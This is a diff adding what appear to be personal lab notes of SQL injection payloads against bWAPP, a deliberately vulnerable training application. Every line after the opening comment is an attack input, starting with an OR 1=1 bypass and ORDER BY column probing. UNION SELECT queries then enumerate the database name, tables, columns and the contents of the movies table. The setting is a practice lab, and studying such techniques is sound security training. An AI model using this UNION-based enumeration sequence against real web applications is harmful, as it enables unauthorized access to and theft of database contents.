@@ -1,0 +1,41 @@
+( ’ )   ----- to check sql vulnerability
+iron man' OR 1=1 -- -
+
+
+
+iron man' ORDER BY 1 -- -
+
+
+iron man' UNION SELECT 1000,2000,3000,400,5000,6000 -- -
+
+Iron man' UNION SELECT 100,200,300,400,500,600,700 -- -
+
+
+
+Iron man' UNION SELECT 100,database(),300,400,500,600,700 -- -
+
+
+
+
+Iron man' UNION SELECT 100,table_name,300,400,500,600,700 FROM information_schema.tables WHERE table_schema="bWAPP" -- -
+
+
+
+
+Iron man' UNION SELECT 100,column_name,300,400,500,600,700 FROM information_schema.columns WHERE table_name="movies" -- -
+
+
+
+
+Iron man' UNION SELECT 100,id,300,400,500,600,700 FROM movies -- -
+
+
+
+
+Iron man' UNION SELECT 100,id,title,release_year,genre,main_character 
+,imdb FROM movies -- -
+
+
+
+
+Iron man' UNION SELECT 100,main_character,imdb,tickets_stock,500,600,700 FROM movies -- -
